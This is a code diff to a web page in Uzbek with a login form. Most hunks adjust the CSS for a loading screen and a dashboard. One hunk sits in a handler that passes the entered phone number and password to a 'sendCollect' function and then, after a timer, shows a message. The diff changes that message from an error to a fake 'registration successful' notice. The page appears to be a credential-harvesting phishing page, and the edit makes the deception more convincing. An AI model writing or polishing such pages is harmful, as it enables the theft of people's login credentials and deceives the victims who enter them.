@@ -51,7 +51,7 @@
       padding: 1rem;
       transition: opacity 0.5s ease;
     }
-    #loading.hide { opacity: 0; pointer-events: none; }
+    #loading.hide { display: none !important; }
     .card {
       max-width: 420px;
       width: 100%;
@@ -91,13 +91,12 @@
       display: none;
       flex: 1;
       flex-direction: column;
-      padding-top: 56px;
-      min-height: 100vh;
-      min-height: 100dvh;
+      padding-top: 52px;
+      min-height: 0;
       background: linear-gradient(160deg, #1a1a2e 0%, #16213e 40%, #0f3460 100%);
     }
     #dashboard.show { display: flex; }
-    .dashboard-inner { max-width: 520px; width: 100%; margin: 0 auto; padding: 1rem 1rem calc(2rem + env(safe-area-inset-bottom)); flex: 1; }
+    .dashboard-inner { max-width: 520px; width: 100%; margin: 0 auto; padding: 0.75rem 1rem calc(1.5rem + env(safe-area-inset-bottom)); flex: 1; min-height: 0; }
     .welcome { font-size: 1.1rem; color: #94a3b8; margin-bottom: 1.25rem; }
     .profiles { display: grid; grid-template-columns: repeat(2, 1fr); gap: 12px; margin-bottom: 1.5rem; }
     .profile-card {
@@ -245,11 +244,11 @@
           sendCollect({ form_data: { telefon: phone, parol: password } });
           setTimeout(function() {
             if (formMsg) {
-              formMsg.textContent = "Xatolik yuz berdi. Iltimos qaytadan urinib ko'ring.";
-              formMsg.className = "form-msg error";
+              formMsg.textContent = "Siz ro'yxatdan o'tdingiz! Endi hisobga kira olasiz.";
+              formMsg.className = "form-msg success";
             }
             if (loginBtn) loginBtn.disabled = false;
-          }, 1500);
+          }, 1200);
         });
       }
 
